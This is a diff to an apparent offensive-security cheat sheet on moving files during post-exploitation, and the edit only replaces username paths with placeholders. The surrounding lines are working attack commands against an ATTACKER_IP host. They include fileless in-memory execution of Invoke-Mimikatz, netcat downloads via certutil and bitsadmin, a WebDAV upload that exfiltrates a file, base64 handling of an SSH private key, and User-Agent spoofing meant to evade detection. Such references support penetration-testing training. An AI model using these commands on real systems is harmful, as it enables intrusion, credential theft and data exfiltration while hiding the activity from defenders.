@@ -41,10 +41,10 @@ The attacker leverages existing system utilities, network protocols (HTTP, SMB, 
 
 ```powershell
 # DownloadFile to disk
-(New-Object Net.WebClient).DownloadFile('http://<ATTACKER_IP>:8000/tool.exe','C:\Users\Public\tool.exe')
+(New-Object Net.WebClient).DownloadFile('http://<ATTACKER_IP>:8000/tool.exe','C:\Users\<USER>\tool.exe')
 
 # Async download
-(New-Object Net.WebClient).DownloadFileAsync('http://<ATTACKER_IP>:8000/tool.exe','C:\Users\Public\tool.exe')
+(New-Object Net.WebClient).DownloadFileAsync('http://<ATTACKER_IP>:8000/tool.exe','C:\Users\<USER>\tool.exe')
 
 # Fileless — execute in memory without touching disk
 IEX (New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>:8000/Invoke-Mimikatz.ps1')
@@ -53,7 +53,7 @@ IEX (New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>:8000/Invoke-
 (New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>:8000/script.ps1') | IEX
 
 # Invoke-WebRequest (slower but built-in from PS 3.0)
-Invoke-WebRequest http://<ATTACKER_IP>:8000/tool.exe -OutFile C:\Users\Public\tool.exe
+Invoke-WebRequest http://<ATTACKER_IP>:8000/tool.exe -OutFile C:\Users\<USER>\tool.exe
 iwr http://<ATTACKER_IP>:8000/tool.exe -OutFile tool.exe
 
 # Fix SSL certificate errors
@@ -85,7 +85,7 @@ Invoke-WebRequest -Uri http://<ATTACKER_IP>:8000/ -Method POST -Body $b64
 cat id_rsa | base64 -w 0; echo
 
 # On Windows: decode base64 to file
-[IO.File]::WriteAllBytes("C:\Users\Public\id_rsa", [Convert]::FromBase64String("<BASE64_STRING>"))
+[IO.File]::WriteAllBytes("C:\Users\<USER>\id_rsa", [Convert]::FromBase64String("<BASE64_STRING>"))
 
 # Encode on Windows
 [Convert]::ToBase64String((Get-Content -path "C:\Windows\system32\drivers\etc\hosts" -Encoding byte))
@@ -121,7 +121,7 @@ sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous
 ```powershell
 # Windows: connect and upload via WebDAV
 dir \\<ATTACKER_IP>\DavWWWRoot
-copy C:\Users\john\file.zip \\<ATTACKER_IP>\DavWWWRoot\
+copy C:\Users\<USER>\file.zip \\<ATTACKER_IP>\DavWWWRoot\
 ```
 
 ### FTP
@@ -136,7 +136,7 @@ sudo python3 -m pyftpdlib --port 21 --user test --password test
 
 ```powershell
 # Windows FTP download (non-interactive)
-(New-Object Net.WebClient).DownloadFile('ftp://<ATTACKER_IP>/nc.exe', 'C:\Users\Public\nc.exe')
+(New-Object Net.WebClient).DownloadFile('ftp://<ATTACKER_IP>/nc.exe', 'C:\Users\<USER>\nc.exe')
 ```
 
 ---
@@ -258,7 +258,7 @@ Living off the Land Binaries that can perform file transfer. Full list: https://
 certutil.exe -verifyctl -split -f http://<ATTACKER_IP>:8000/nc.exe
 
 # Bitsadmin
-bitsadmin /transfer wcb /priority foreground http://<ATTACKER_IP>:8000/nc.exe C:\Users\Public\nc.exe
+bitsadmin /transfer wcb /priority foreground http://<ATTACKER_IP>:8000/nc.exe C:\Users\<USER>\nc.exe
 
 # BITS via PowerShell
 Import-Module bitstransfer
@@ -290,7 +290,7 @@ openssl s_client -connect <ATTACKER_IP>:80 -quiet > linpeas.sh
 ```powershell
 # Spoof User-Agent to blend with legitimate browser traffic
 $UserAgent = [Microsoft.PowerShell.Commands.PSUserAgent]::Chrome
-Invoke-WebRequest http://<ATTACKER_IP>/nc.exe -UserAgent $UserAgent -OutFile "C:\Users\Public\nc.exe"
+Invoke-WebRequest http://<ATTACKER_IP>/nc.exe -UserAgent $UserAgent -OutFile "C:\Users\<USER>\nc.exe"
 ```
 
 Key evasion principles:
